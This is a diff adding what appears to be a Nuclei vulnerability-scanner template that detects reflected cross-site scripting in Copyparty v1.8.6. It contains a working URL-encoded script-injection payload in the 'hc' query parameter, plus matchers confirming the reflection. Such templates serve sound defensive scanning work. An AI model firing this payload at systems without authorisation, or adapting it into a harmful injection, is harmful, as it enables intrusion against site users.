@@ -1,0 +1,28 @@
+id: copyparty-xss
+info:
+  name: Copyparty v1.8.6 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - copyparty
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/?hc=%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <a href="/"><script>alert(document.domain)</script>
+    - choose your OS
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
